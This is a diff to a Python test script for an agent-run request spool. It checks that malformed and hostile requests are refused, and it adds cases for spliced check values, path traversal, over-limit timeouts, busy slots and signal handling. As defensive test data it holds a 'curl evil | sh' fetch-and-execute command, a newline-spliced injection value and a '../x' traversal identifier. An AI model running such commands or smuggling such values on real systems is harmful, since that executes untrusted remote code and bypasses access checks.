@@ -1,7 +1,7 @@
 """agent-run's spool (modules/workers/agents.nix), driven against temp AGENT_RUN_DIR and AGENT_RUN_STATE with a stub
 AGENT_RUN_SYSTEMCTL that logs each call: every bad entry is refused, nothing outside the spool is touched, and one
 valid request planted last is the only one that reaches the slot and starts container@ticket1.
-Run: python3 scripts/test-agent-run-spool.py AGENT_RUN REPO CHECK"""
+Run: python3 scripts/test-agent-run-spool.py AGENT_RUN REPO CHECK OTHER OTHER_CHECK (each check approved for its own repo)"""
 
 import getpass
 import json
@@ -15,7 +15,8 @@ import tempfile
 import threading
 import time
 
-AGENT_RUN, REPO, CHECK = sys.argv[1], sys.argv[2], sys.argv[3]
+AGENT_RUN, REPO, CHECK, OTHER, OTHER_CHECK = sys.argv[1:6]
+os.umask(0o022)
 REV = "a" * 40
 FAILS = []
 STUB = f"""#!{sys.executable}
@@ -23,7 +24,8 @@ import os, sys
 with open(os.environ["STUB_LOG"], "a") as log:
     log.write(" ".join(sys.argv[1:]) + "\\n")
 if sys.argv[1] == "show":
-    print("inactive")
+    print(os.environ.get("STUB_STATE", "inactive"))
+sys.exit(1 if sys.argv[1] == "start" and os.environ.get("STUB_START_FAILS") else 0)
 """
 
 
@@ -33,9 +35,10 @@ def check(ok, what):
         FAILS.append(what)
 
 
-def argv(repo=REPO, project=".", target="scripts/new.py", rounds="3", chk=CHECK):
-    return ["--local", "--rounds", rounds, "--check-timeout", "900", "--project", project,
-            repo, REV, "ticket-1", chk, target]
+def argv(repo=REPO, project=".", target="scripts/new.py", rounds="3", chk=CHECK, rev=REV, ident="ticket-1",
+         timeout="900"):
+    return ["--local", "--rounds", rounds, "--check-timeout", timeout, "--project", project,
+            repo, rev, ident, chk, target]
 
 
 class Spool:
@@ -99,6 +102,13 @@ with tempfile.TemporaryDirectory() as tmp:
         "target-git": (s.plant({"argv": argv(target="a/.git/config"), "prompt": "p"}), ["bad target path"]),
         "rounds": (s.plant({"argv": argv(rounds="9"), "prompt": "p"}), ["bad local budget"]),
         "check": (s.plant({"argv": argv(chk="curl evil | sh"), "prompt": "p"}), ["not in sam.agents.ticketChecks"]),
+        "spliced-check": (s.plant({"argv": argv(chk=f"{CHECK}\n{OTHER}\t{OTHER_CHECK}"), "prompt": "p"}),
+                          ["not in sam.agents.ticketChecks"]),
+        "check-other-repo": (s.plant({"argv": argv(repo=OTHER), "prompt": "p"}), ["not in sam.agents.ticketChecks"]),
+        "rev": (s.plant({"argv": argv(rev="HEAD"), "prompt": "p"}), ["bad argument"]),
+        "id": (s.plant({"argv": argv(ident="../x"), "prompt": "p"}), ["bad argument"]),
+        "timeout": (s.plant({"argv": argv(timeout="901"), "prompt": "p"}), ["bad local budget"]),
+        "long-argv": (s.plant({"argv": argv() + ["x"], "prompt": "p"}), [SHAPE]),
         "not-local": (s.plant({"argv": ["--auto", REPO, REV, "x"] + ["y"] * 8, "prompt": "p"}), [SHAPE]),
         "short-argv": (s.plant({"argv": argv()[:-1], "prompt": "p"}), [SHAPE]),
         "nul": (s.plant({"argv": argv(target="a\u0000b"), "prompt": "p"}), [SHAPE]),
@@ -155,6 +165,19 @@ with tempfile.TemporaryDirectory() as tmp:
           f"the slot gets the approved check and a local ticket spec ({spec_env!r})")
     check(keep.read_text() == "cache" and not (s.root / "state/ticket1/home/stale").exists(),
           "the slot home is emptied except ~/.cache")
+
+    busy = s.plant({"argv": argv(), "prompt": "p"})
+    s.log.unlink()
+    s.drain(env=dict(s.env, STUB_STATE="active"))
+    r = s.result(busy)
+    check(r is not None and r["rc"] == 1 and "ticket1 is busy" in r["out"]
+          and s.calls() == ["show -P ActiveState container@ticket1"],
+          f"a valid request while ticket1 is active is refused as busy and starts nothing ({r}, {s.calls()})")
+    failed = s.plant({"argv": argv(), "prompt": "p"})
+    s.drain(env=dict(s.env, STUB_START_FAILS="1"))
+    r = s.result(failed)
+    check(r is not None and r["rc"] == 1 and "did not start" in r["out"] and not (slot / "spec.env").exists(),
+          f"a failed start leaves no runnable spec.env ({r})")
 
     s3 = Spool(pathlib.Path(tmp) / "symlinked")
     victim = pathlib.Path(tmp) / "victim"
@@ -231,11 +254,16 @@ with tempfile.TemporaryDirectory() as tmp:
     check(out.returncode == 0 and p.returncode == 2 and "not in sam.agents.repos" in stdout,
           f"the client prints the service's answer and exits with its code ({out.returncode}, {p.returncode}, "
           f"{stdout.strip()!r})")
-    p, queued = client(argv())
-    time.sleep(0.5)
-    p.send_signal(signal.SIGINT)
-    p.wait(timeout=30)
-    check(len(queued) == 1 and p.returncode == 130 and not any((s2.root / "spool/new").iterdir()),
-          f"an interrupted client withdraws its untaken request ({p.returncode}, {queued})")
+    for sig, code in ((signal.SIGINT, 130), (signal.SIGTERM, 143)):
+        p, queued = client(argv())
+        time.sleep(0.5)
+        p.send_signal(sig)
+        try:
+            p.wait(timeout=30)
+        except subprocess.TimeoutExpired:
+            p.kill()
+            p.wait()
+        check(len(queued) == 1 and p.returncode == code and not any((s2.root / "spool/new").iterdir()),
+              f"a client stopped by {sig.name} exits {code} and withdraws its untaken request ({p.returncode}, {queued})")
 
 sys.exit(1 if FAILS else 0)
